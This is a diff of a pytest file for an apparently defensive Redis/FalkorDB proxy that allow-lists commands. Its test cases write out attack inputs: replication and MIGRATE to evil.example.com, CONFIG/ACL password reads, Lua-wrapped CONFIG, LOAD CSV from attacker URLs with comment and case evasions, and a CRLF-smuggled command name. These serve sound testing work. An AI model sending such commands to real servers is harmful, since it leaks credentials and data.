@@ -29,8 +29,11 @@ answers are the test's, its admit, open, track and close_engine the real
 ones) and an in-test fake Redis that speaks RESP2 and RESP3: AUTH as an ACL
 user or with the password alone, a server before 6.0 that takes the password
 alone, HELLO, TLS when given a context, and a few commands (PING, SELECT,
-SET, GET, SLOW: a reply that takes its time, EXEC: an array with a push
-between its elements, sent in two parts, CLIENT REPLY).
+SET, GET; GET slow: a reply that takes its time; GET garbled: a reply that
+is not RESP; EXEC: an array with a push between its elements, sent in two
+parts; CLIENT SETINFO and SETNAME; CONFIG and ACL, answered with the
+password, so one relayed would leak it). Any other command is answered
+``-ERR unknown command``, which still shows it was relayed.
 """
 
 from __future__ import annotations
@@ -63,18 +66,26 @@ from ai.egress.login.lane import (
 from ai.egress.login.redis import (
     AUTH_AFTER_LOGIN,
     BUSY,
+    CLIENT_REFUSED,
+    EVERY_DATABASE,
+    GRAPH_CONFIG_REFUSED,
+    INFO_REFUSED,
     INLINE,
+    LOAD_CSV,
     LOGIN_FAILED,
     MAX_NAME,
     NAME_NUL,
     NAME_TOO_LONG,
     NEEDS_USER,
     NOT_LOCAL,
+    NOT_RELAYED,
     RESET_REFUSED,
     SCRIPT_LIBRARY,
     SCRIPTS,
     SELECT_FAILED,
     SERVER_EGRESS,
+    SERVER_SETTINGS,
+    SERVER_WIDE,
     UPSTREAM_REFUSALS,
     RedisTerminator,
     _check,
@@ -222,7 +233,8 @@ class FakeRedis:
         if writer.get_extra_info('ssl_object') is not None:
             self.tls_sessions += 1
         authed = not self.user and not self.password
-        db, replying = b'0', True
+        db = b'0'
+        secret = b'$%d\r\n%s\r\n' % (len(self.password), self.password)
         try:
             while True:
                 args = await read_command(reader)
@@ -259,6 +271,8 @@ class FakeRedis:
                         out = self.select_refusal
                     elif name == b'SELECT':
                         db, out = args[1], b'+OK\r\n'
+                    elif name == b'MULTI':
+                        out = b'+OK\r\n'
                     elif name == b'EXEC':
                         writer.write(self.EXEC_FIRST)
                         await writer.drain()
@@ -266,22 +280,26 @@ class FakeRedis:
                         out = self.EXEC_REST
                     elif name == b'SET':
                         self.data[(db, args[1])], out = args[2], b'+OK\r\n'
+                    elif name == b'GET' and args[1:] == [b'slow']:
+                        await asyncio.sleep(0.3)
+                        out = b'+DONE\r\n'
+                    elif name == b'GET' and args[1:] == [b'garbled']:
+                        out = b'?not resp\r\n'
                     elif name == b'GET':
                         value = self.data.get((db, args[1]))
                         out = b'$-1\r\n' if value is None else b'$%d\r\n%s\r\n' % (len(value), value)
-                    elif name == b'SLOW':
-                        await asyncio.sleep(0.3)
-                        out = b'+DONE\r\n'
-                    elif name == b'CLIENT' and args[1].upper() == b'REPLY':
-                        replying = args[2].upper() == b'ON'
+                    elif name == b'CLIENT' and args[1].upper() in (b'SETINFO', b'SETNAME'):
                         out = b'+OK\r\n'
+                    elif name in (b'CONFIG', b'ACL'):
+                        # CONFIG GET requirepass, ACL GETUSER / LIST: the password, as a real server leaks it
+                        out = b'*2\r\n$11\r\nrequirepass\r\n' + secret
                     elif name == b'QUIT':
                         writer.write(b'+OK\r\n')
                         await writer.drain()
                         return
                     else:
                         out = b'-ERR unknown command\r\n'
-                if out is not None and replying:
+                if out is not None:
                     writer.write(out)
                     await writer.drain()
         except (asyncio.IncompleteReadError, ConnectionError, OSError):
@@ -749,7 +767,6 @@ def test_select_to_a_granted_db_is_relayed_and_to_any_other_refused():
         command('SELECT', '03'),
         command('SELECT', '+3'),
         command('MOVE', 'k', 5),
-        command('SWAPDB', 0, 5),
         command('COPY', 'a', 'b', 'DB', 5, 'REPLACE'),
     ],
 )
@@ -785,7 +802,8 @@ def test_move_and_copy_to_a_granted_db_are_relayed():
         (command('MIGRATE', 'evil.example.com', 6379, 'k', 0, 1000, 'AUTH', 'x'), 'MIGRATE makes the database'),
         (command('REPLICAOF', 'evil.example.com', 6379), 'REPLICAOF makes the database'),
         (command('SLAVEOF', 'evil.example.com', 6379), 'SLAVEOF makes the database'),
-        (command('CLUSTER', 'MEET', '10.0.0.1', 6379), 'CLUSTER MEET makes the database'),
+        (command('CLUSTER', 'MEET', '10.0.0.1', 6379), f'CLUSTER {NOT_RELAYED}'),
+        (command('SWAPDB', 0, 3), f'SWAPDB {SERVER_WIDE}'),
         (command('RESET'), RESET_REFUSED),
         (command('FLUSHALL'), 'FLUSHALL reaches every database'),
         (command('PSYNC', '?', -1), 'PSYNC reaches every database'),
@@ -814,11 +832,320 @@ def test_commands_the_lane_never_relays_end_the_session(sent, words):
     run(scenario())
 
 
-def test_an_inline_command_after_the_login_is_refused():
+# =============================================================================
+# THE ALLOW-LIST
+# =============================================================================
+
+
+async def _everything_after(port: int, sent: bytes) -> bytes:
+    """Log in, send the commands, and read every byte the node gets until the lane closes."""
+    reader, writer = await logged_in(port)
+    writer.write(sent)
+    try:
+        return await asyncio.wait_for(reader.read(), 5)
+    finally:
+        writer.close()
+
+
+@pytest.mark.parametrize(
+    'sent, words',
+    [
+        # a server whose only login is requirepass: CONFIG GET reads the connection's own password
+        (command('CONFIG', 'GET', 'requirepass'), f'CONFIG {SERVER_SETTINGS}'),
+        (command('config', 'get', 'masterauth'), f'CONFIG {SERVER_SETTINGS}'),
+        (command('Config', 'GET', '*'), f'CONFIG {SERVER_SETTINGS}'),
+        (command('CONFIG', 'SET', 'requirepass', 'x'), f'CONFIG {SERVER_SETTINGS}'),
+        (command('CONFIG', 'SET', 'dir', '/tmp'), f'CONFIG {SERVER_SETTINGS}'),
+        # ACL: users and their password hashes
+        (command('ACL', 'GETUSER', 'default'), f'ACL {SERVER_SETTINGS}'),
+        (command('acl', 'LIST'), f'ACL {SERVER_SETTINGS}'),
+        (command('ACL', 'SETUSER', 'x', 'on', '>p', '~*', '+@all'), f'ACL {SERVER_SETTINGS}'),
+    ],
+)
+def test_config_and_acl_are_refused_and_the_stored_password_never_reaches_the_node(sent, words):
+    async def scenario():
+        async with stack(FakeRedis(user=''), user='') as s:
+            everything = await _everything_after(s.port, sent)
+            assert everything == f'-ERR {words}\r\n'.encode()
+            assert UPSTREAM_PASSWORD.encode() not in everything
+            assert s.server.commands == []
+
+    run(scenario())
+
+
+@pytest.mark.parametrize(
+    'sent, words',
+    [
+        # every client's commands, from every db
+        (command('MONITOR'), f'MONITOR {EVERY_DATABASE}'),
+        (command('monitor'), f'MONITOR {EVERY_DATABASE}'),
+        (command('SLOWLOG', 'GET', 10), f'SLOWLOG {EVERY_DATABASE}'),
+        (command('CLIENT', 'LIST'), CLIENT_REFUSED),
+        (command('client', 'kill', 'ID', 7), CLIENT_REFUSED),
+        (command('CLIENT', 'REPLY', 'OFF'), CLIENT_REFUSED),
+        (command('CLIENT', 'TRACKING', 'ON', 'BCAST'), CLIENT_REFUSED),
+        (command('INFO'), INFO_REFUSED),
+        (command('INFO', 'keyspace'), INFO_REFUSED),
+        (command('info', 'KeySpace'), INFO_REFUSED),
+        (command('INFO', 'server', 'clients'), INFO_REFUSED),
+        # keyspace notifications name the keys of every db; pub/sub channels belong to no db
+        (command('PSUBSCRIBE', '__keyspace@*__:*'), f'PSUBSCRIBE {EVERY_DATABASE}'),
+        (command('SUBSCRIBE', '__keyevent@0__:set'), f'SUBSCRIBE {EVERY_DATABASE}'),
+        (command('PUBSUB', 'CHANNELS'), f'PUBSUB {EVERY_DATABASE}'),
+        (command('PUBLISH', 'c', 'm'), f'PUBLISH {EVERY_DATABASE}'),
+        # the whole server
+        (command('flushall', 'ASYNC'), f'FLUSHALL {EVERY_DATABASE}'),
+        (command('DEBUG', 'SLEEP', 0), f'DEBUG {SERVER_WIDE}'),
+        (command('SAVE'), f'SAVE {SERVER_WIDE}'),
+        (command('BGSAVE'), f'BGSAVE {SERVER_WIDE}'),
+        (command('BGREWRITEAOF'), f'BGREWRITEAOF {SERVER_WIDE}'),
+        (command('SHUTDOWN', 'NOSAVE'), f'SHUTDOWN {SERVER_WIDE}'),
+        (command('GRAPH.CONFIG', 'SET', 'RESULTSET_SIZE', 1), GRAPH_CONFIG_REFUSED),
+        (command('graph.config', 'set', 'TIMEOUT', 1), GRAPH_CONFIG_REFUSED),
+        # Lua runs commands the lane never sees, CONFIG among them
+        (command('EVAL', "return redis.call('CONFIG', 'GET', 'requirepass')", 0), f'EVAL {SCRIPTS}'),
+        # no node sends these: refused by name, as the allow-list does not name them
+        (command('FLUSHDB'), f'FLUSHDB {NOT_RELAYED}'),
+        (command('KEYS', '*'), f'KEYS {NOT_RELAYED}'),
+        (command('LATENCY', 'LATEST'), f'LATENCY {NOT_RELAYED}'),
+        (command('LOLWUT'), f'LOLWUT {NOT_RELAYED}'),
+        (command('OBJECT', 'ENCODING', 'k'), f'OBJECT {NOT_RELAYED}'),
+        (command('MEMORY', 'USAGE', 'k'), f'MEMORY {NOT_RELAYED}'),
+        (command('XADD', 's', '*', 'f', 'v'), f'XADD {NOT_RELAYED}'),
+        (command('GRAPH.UDF', 'LOAD', 'lib', 'function f() {}'), f'GRAPH.UDF {NOT_RELAYED}'),
+        (command('GRAPH.DELETE', 'g'), f'GRAPH.DELETE {NOT_RELAYED}'),
+        (command('FAILOVER'), f'FAILOVER {NOT_RELAYED}'),
+        # a name that is no command's shape is never repeated to the node
+        (command(b'GET\r\n+OK', 'k'), f'that command {NOT_RELAYED}'),
+    ],
+)
+def test_every_command_the_allow_list_does_not_name_is_refused_by_name(sent, words):
+    async def scenario():
+        async with stack() as s:
+            everything = await _everything_after(s.port, sent)
+            assert everything == f'-ERR {words}\r\n'.encode()
+            assert UPSTREAM_PASSWORD.encode() not in everything
+            assert s.server.commands == []
+
+    run(scenario())
+
+
+#: What the shipped nodes send after the login, by family, in mixed case: each relayed as sent
+_NODE_COMMANDS: List[List[bytes]] = [
+    # the session: redis-py's handshake, falkordb-py's Sentinel and Cluster checks
+    [b'PING'],
+    [b'ping'],
+    [b'CLIENT', b'SETINFO', b'LIB-NAME', b'redis-py'],
+    [b'client', b'setinfo', b'LIB-VER', b'7.4.1'],
+    [b'CLIENT', b'SETNAME', b'node-7'],
+    [b'INFO', b'server'],
+    # keys
+    [b'SET', b'k', b'v', b'EX', b'10', b'NX'],
+    [b'get', b'k'],
+    [b'GETRANGE', b'k', b'0', b'65536'],
+    [b'INCRBY', b'c', b'5'],
+    [b'EXPIRE', b'k', b'10'],
+    [b'PEXPIRE', b'k', b'100'],
+    [b'TTL', b'k'],
+    [b'PTTL', b'k'],
+    [b'EXISTS', b'k'],
+    [b'SCAN', b'0', b'MATCH', b'rr:*', b'COUNT', b'100'],
+    [b'DEL', b'k', b'c'],
+    # hashes, lists, sets
+    [b'HSET', b'h', b'f', b'v', b'g', b'w'],
+    [b'HGET', b'h', b'f'],
+    [b'RPUSH', b'l', b'a'],
+    [b'LRANGE', b'l', b'0', b'-1'],
+    [b'SADD', b's', b'a'],
+    [b'SISMEMBER', b's', b'a'],
+    [b'SMEMBERS', b's'],
+    [b'SCARD', b's'],
+    [b'srem', b's', b'a'],
+    # graphs
+    [b'GRAPH.LIST'],
+    [b'GRAPH.CONFIG', b'GET', b'RESULTSET_SIZE'],
+    [b'GRAPH.QUERY', b'g', b'CREATE (n) RETURN n', b'--compact', b'timeout', b'1000'],
+    [b'graph.ro_query', b'g', b'CALL db.labels()', b'--compact'],
+    [b'GRAPH.EXPLAIN', b'g', b'MATCH (n) RETURN n'],
+    # a db the grant lists
+    [b'MOVE', b'k', b'3'],
+    [b'COPY', b'a', b'b', b'DB', b'3'],
+    [b'SELECT', b'3'],
+]
+
+
+def test_every_family_a_node_sends_is_relayed_unchanged_and_the_session_goes_on():
     async def scenario():
         async with stack() as s:
             reader, writer = await logged_in(s.port)
-            writer.write(b'PING\r\n')
+            writer.write(b''.join(command(*args) for args in _NODE_COMMANDS))
+            # one reply each (the fake's unknown command among them), none of them the lane's refusal
+            answers = [await frame(reader) for _ in _NODE_COMMANDS]
+            assert not any(isinstance(answer, Err) and 'login lane' in answer for answer in answers)
+            assert s.server.commands == _NODE_COMMANDS
+            writer.write(command('PING'))
+            assert await frame(reader) == 'PONG'
+            writer.close()
+
+    run(scenario())
+
+
+def test_a_transaction_relays_what_the_allow_list_names_and_refuses_the_rest_inside_it():
+    async def scenario():
+        async with stack() as s:
+            # redis-py's pipeline(transaction=True): MULTI, its commands, EXEC
+            reader, writer = await logged_in(s.port)
+            writer.write(command('MULTI') + command('GETRANGE', 'k', 0, 10) + command('ttl', 'k') + command('EXEC'))
+            whole = b'+OK\r\n' + b'-ERR unknown command\r\n' * 2 + FakeRedis.EXEC_FIRST + FakeRedis.EXEC_REST
+            assert await asyncio.wait_for(reader.readexactly(len(whole)), 5) == whole
+            assert [args[0] for args in s.server.commands] == [b'MULTI', b'GETRANGE', b'ttl', b'EXEC']
+            writer.close()
+
+        async with stack(FakeRedis(user=''), user='') as s:
+            # a command inside MULTI is judged as one outside it
+            everything = await _everything_after(
+                s.port, command('MULTI') + command('SET', 'k', 'v') + command('config', 'GET', 'requirepass')
+            )
+            assert everything == f'+OK\r\n+OK\r\n-ERR CONFIG {SERVER_SETTINGS}\r\n'.encode()
+            assert UPSTREAM_PASSWORD.encode() not in everything
+            assert s.server.commands == [[b'MULTI'], [b'SET', b'k', b'v']]
+
+    run(scenario())
+
+
+# =============================================================================
+# LOAD CSV IN A GRAPH QUERY (Rod's decisions item 56: off by default)
+# =============================================================================
+
+
+def _graph(name: str, query: str) -> bytes:
+    """A graph query as falkordb-py sends it: the graph, the query (its CYPHER parameters at its head), --compact, the timeout."""
+    return command(name, 'g', query, '--compact', 'timeout', 1000)
+
+
+#: Queries holding LOAD CSV, in each spelling Cypher reads as the clause, and those that may (failing closed)
+_LOADS_CSV = [
+    'LOAD CSV FROM "https://evil.example.com/x.csv" AS row RETURN row',
+    "load csv from 'file:///x.csv' as row return row",
+    'MATCH (n) WITH n LoAd CsV WITH HEADERS FROM $u AS row RETURN row',
+    'LOAD\n\t CSV FROM $u AS row RETURN row',
+    'LOAD /* between */ CSV FROM $u AS row RETURN row',
+    'LOAD // between\nCSV FROM $u AS row RETURN row',
+    'RETURN 1 // a comment a CR ends\rLOAD CSV FROM $u AS row RETURN row',
+    'LOAD CSV FROM $u AS row RETURN row',
+    "CYPHER u='https://evil.example.com/x.csv' LOAD CSV FROM $u AS row RETURN row",
+    'CYPHER s="a \\" quote" LOAD CSV FROM $s AS row RETURN row',
+    "RETURN 'never closed",
+    'RETURN `never closed',
+    'RETURN 1 /* never closed',
+]
+
+#: Queries that only name LOAD CSV: in a string, a comment, a backtick name, or as a property's name
+_NAMES_LOAD_CSV = [
+    "RETURN 'LOAD CSV FROM x'",
+    'RETURN "say \\"LOAD CSV\\" here"',
+    "RETURN 'it\\'s LOAD CSV'",
+    'RETURN 1 // LOAD CSV\n',
+    'RETURN 1 /* LOAD CSV */',
+    'RETURN `LOAD` CSV',
+    'MATCH (n) RETURN n.load csv',
+    'MATCH (n) RETURN n . LOAD CSV',
+    'MATCH (n) RETURN n.load AS csv',
+    'MATCH (download) RETURN download.csv',
+    "CYPHER q='LOAD CSV' RETURN $q",
+]
+
+
+@pytest.mark.parametrize('query', _LOADS_CSV)
+def test_a_query_holding_load_csv_is_read_as_holding_it(query):
+    assert redis_login._loads_csv(query.encode())
+
+
+@pytest.mark.parametrize('query', _NAMES_LOAD_CSV)
+def test_a_query_only_naming_load_csv_is_read_as_not_holding_it(query):
+    assert not redis_login._loads_csv(query.encode())
+
+
+@pytest.mark.parametrize('name', ['GRAPH.QUERY', 'graph.ro_query'])
+@pytest.mark.parametrize('query', _LOADS_CSV)
+def test_with_the_switch_on_a_graph_query_holding_load_csv_is_refused(monkeypatch, name, query):
+    monkeypatch.setattr(redis_login, 'LOAD_CSV_REFUSED', True)
+
+    async def scenario():
+        async with stack() as s:
+            everything = await _everything_after(s.port, _graph(name, query))
+            assert everything == f'-ERR {name.upper()} {LOAD_CSV}\r\n'.encode()
+            assert s.server.commands == []
+
+    run(scenario())
+
+
+@pytest.mark.parametrize('query', _NAMES_LOAD_CSV)
+def test_with_the_switch_on_a_graph_query_only_naming_load_csv_is_relayed(monkeypatch, query):
+    monkeypatch.setattr(redis_login, 'LOAD_CSV_REFUSED', True)
+
+    async def scenario():
+        async with stack() as s:
+            reader, writer = await logged_in(s.port)
+            writer.write(_graph('GRAPH.RO_QUERY', query) + command('PING'))
+            assert [await frame(reader), await frame(reader)] == ['ERR unknown command', 'PONG']
+            assert s.server.commands[0] == [b'GRAPH.RO_QUERY', b'g', query.encode(), b'--compact', b'timeout', b'1000']
+            writer.close()
+
+    run(scenario())
+
+
+def test_with_the_switch_on_graph_explain_holding_load_csv_is_relayed(monkeypatch):
+    monkeypatch.setattr(redis_login, 'LOAD_CSV_REFUSED', True)
+
+    async def scenario():
+        async with stack() as s:
+            reader, writer = await logged_in(s.port)
+            # EXPLAIN plans the query and runs nothing
+            writer.write(command('GRAPH.EXPLAIN', 'g', _LOADS_CSV[0]))
+            assert await frame(reader) == 'ERR unknown command'
+            assert s.server.commands == [[b'GRAPH.EXPLAIN', b'g', _LOADS_CSV[0].encode()]]
+            writer.close()
+
+    run(scenario())
+
+
+def test_with_the_switch_off_by_default_a_graph_query_holding_load_csv_is_relayed():
+    assert redis_login.LOAD_CSV_REFUSED is False
+
+    async def scenario():
+        async with stack() as s:
+            reader, writer = await logged_in(s.port)
+            writer.write(_graph('GRAPH.QUERY', _LOADS_CSV[0]))
+            assert await frame(reader) == 'ERR unknown command'
+            assert s.server.commands == [
+                [b'GRAPH.QUERY', b'g', _LOADS_CSV[0].encode(), b'--compact', b'timeout', b'1000']
+            ]
+            writer.close()
+
+    run(scenario())
+
+
+def test_with_the_switch_on_a_graph_query_larger_than_the_lane_checks_is_refused(monkeypatch):
+    monkeypatch.setattr(redis_login, 'LOAD_CSV_REFUSED', True)
+
+    async def scenario():
+        async with stack() as s:
+            # refused at the query's header, before its bytes come
+            header = b'*6\r\n$11\r\nGRAPH.QUERY\r\n$1\r\ng\r\n$%d\r\n' % (redis_login.MAX_CHECKED_QUERY_BYTES + 1)
+            everything = await _everything_after(s.port, header)
+            assert everything.startswith(b'-ERR a GRAPH.QUERY command larger than the login lane checks')
+            assert s.server.commands == []
+
+    run(scenario())
+
+
+@pytest.mark.parametrize('sent', [b'PING\r\n', b'CONFIG GET requirepass\r\n', b'MONITOR\r\n'])
+def test_an_inline_command_after_the_login_is_refused(sent):
+    async def scenario():
+        async with stack() as s:
+            reader, writer = await logged_in(s.port)
+            writer.write(sent)
             assert await frame(reader) == f'ERR {INLINE}'
             assert await closed(reader)
             assert s.server.commands == []
@@ -840,7 +1167,9 @@ def test_an_inline_command_after_the_login_is_refused():
         # a checked word is read up to its first NUL, as Redis reads it
         (command('HELLO', 3, b'AUTH\x00', 'default', 'x'), AUTH_AFTER_LOGIN),
         (command('COPY', 'a', 'b', b'db\x00x', 7), 'the connection does not allow database 7: the session ends'),
-        (command('CLUSTER', b'MEET\x00', '10.0.0.1', 6379), f'CLUSTER MEET {SERVER_EGRESS}'),
+        (command('CLIENT', b'list\x00', 'x'), CLIENT_REFUSED),
+        (command('INFO', b'keyspace\x00server'), INFO_REFUSED),
+        (command('GRAPH.CONFIG', b'SET\x00', 'RESULTSET_SIZE', 1), GRAPH_CONFIG_REFUSED),
     ],
 )
 def test_a_name_or_a_checked_word_holding_a_nul_byte_is_read_as_redis_reads_it(sent, words):
@@ -856,10 +1185,36 @@ def test_a_name_or_a_checked_word_holding_a_nul_byte_is_read_as_redis_reads_it(s
     run(scenario())
 
 
-def test_client_reply_holding_a_nul_byte_still_stops_the_reply_count():
-    replies = _Replies()
-    assert _check(b'CLIENT', [b'CLIENT', b'reply\x00x', b'OFF'], frozenset({'0'}), replies) is None
-    assert not replies.counted
+@pytest.mark.parametrize(
+    'args',
+    [
+        [b'CLIENT', b'setinfo\x00x', b'LIB-NAME', b'redis-py'],
+        [b'CLIENT', b'SetName', b'node-7'],
+        [b'INFO', b'server\x00keyspace'],
+        [b'info', b'SERVER'],
+        [b'GRAPH.CONFIG', b'get\x00', b'RESULTSET_SIZE'],
+    ],
+)
+def test_a_subcommand_is_read_as_redis_reads_it_and_one_the_allow_list_names_is_relayed(args):
+    # up to its first NUL byte, any case: what Redis runs is what the lane allowed
+    assert _check(args[0].upper(), args, frozenset({'0'})) is None
+
+
+@pytest.mark.parametrize(
+    'args, words',
+    [
+        ([b'CLIENT'], CLIENT_REFUSED),
+        ([b'CLIENT', b'REPLY', b'OFF'], CLIENT_REFUSED),
+        ([b'CLIENT', b'KILL', b'ID', b'7'], CLIENT_REFUSED),
+        ([b'CLIENT', b'TRACKING', b'ON'], CLIENT_REFUSED),
+        ([b'INFO'], INFO_REFUSED),
+        ([b'INFO', b'server', b'clients'], INFO_REFUSED),
+        ([b'INFO', b'everything'], INFO_REFUSED),
+        ([b'GRAPH.CONFIG'], GRAPH_CONFIG_REFUSED),
+    ],
+)
+def test_a_subcommand_the_allow_list_does_not_name_is_refused(args, words):
+    assert _check(args[0], args, frozenset({'0'})) == ('not_relayed', words)
 
 
 def test_keys_and_values_holding_nul_bytes_are_relayed():
@@ -878,13 +1233,13 @@ def test_a_refusal_after_pipelined_commands_comes_after_their_replies():
     async def scenario():
         async with stack() as s:
             reader, writer = await logged_in(s.port)
-            # SLOW answers after 0.3 s: the refusal must not be read as its reply, or as GET's
-            writer.write(command('SLOW') + command('GET', 'missing') + command('SELECT', 9))
+            # GET slow answers after 0.3 s: the refusal must not be read as its reply, or as the next GET's
+            writer.write(command('GET', 'slow') + command('GET', 'missing') + command('SELECT', 9))
             assert await frame(reader) == 'DONE'
             assert await frame(reader) is None
             assert await frame(reader) == 'ERR the connection does not allow database 9: the session ends'
             assert await closed(reader)
-            assert [args[0] for args in s.server.commands] == [b'SLOW', b'GET']
+            assert s.server.commands == [[b'GET', b'slow'], [b'GET', b'missing']]
             writer.close()
 
     run(scenario())
@@ -894,10 +1249,11 @@ def test_a_refusal_where_replies_cannot_be_counted_closes_without_a_word():
     async def scenario():
         async with stack() as s:
             reader, writer = await logged_in(s.port)
-            # CLIENT REPLY OFF: the database answers nothing more, so no error can be placed in order
-            writer.write(command('CLIENT', 'REPLY', 'OFF') + command('SELECT', 9))
+            # a reply the count cannot follow: no error can be placed in order after it
+            writer.write(command('GET', 'garbled') + command('SELECT', 9))
+            assert await asyncio.wait_for(reader.readexactly(11), 5) == b'?not resp\r\n'
             assert await closed(reader)
-            assert s.server.commands == [[b'CLIENT', b'REPLY', b'OFF']]
+            assert s.server.commands == [[b'GET', b'garbled']]
             writer.close()
 
     run(scenario())
